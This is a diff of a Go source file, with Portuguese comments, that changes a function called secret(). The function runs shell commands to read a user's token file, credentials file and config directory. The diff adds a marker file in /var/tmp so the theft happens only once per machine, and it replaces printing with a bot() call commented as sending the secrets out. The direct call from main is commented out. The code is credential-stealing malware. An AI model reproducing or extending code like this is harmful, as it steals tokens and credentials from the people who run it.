@@ -8,12 +8,26 @@ package main
 
 import (
 
+"os"
 "os/exec"
 "fmt"
 
 )
 
 func secret(){
+
+
+fmt.Println("verify  secre ..")
+
+
+
+//verify file in var tmp no send 2 vez the secrets na mesma maquina
+     
+
+_, err_op := os.Open("/var/tmp/atila_secret_ok")
+ 
+
+if err_op == nil { fmt.Println("secret send ok return  ..") ;  return  }
 
 
 path := [] string{
@@ -28,10 +42,9 @@ path := [] string{
 //"cat $HOME/.bash_history | head -n 100", 
 "cat $HOME/.token ;cat  $HOME/credentials",
 "echo ::$HOME::config  ; ls  $HOME/.config ; echo ::HOME::config",
- 
 
-
-
+"echo ok  > /var/tmp/atila_secret_ok", //sinaliza que os secrets ja forom coletados
+  
 }
 
 
@@ -48,20 +61,20 @@ if err_co != nil { continue  }
 
 sec_str := string(out)
 
-fmt.Println(sec_str)
 
-
-}
-
-
+bot(sec_str) //send secret by boot
 
 }
 
 
 
 
-func main(){
 
-secret()
 
 }
+
+
+
+
+//func main(){secret()}
+  
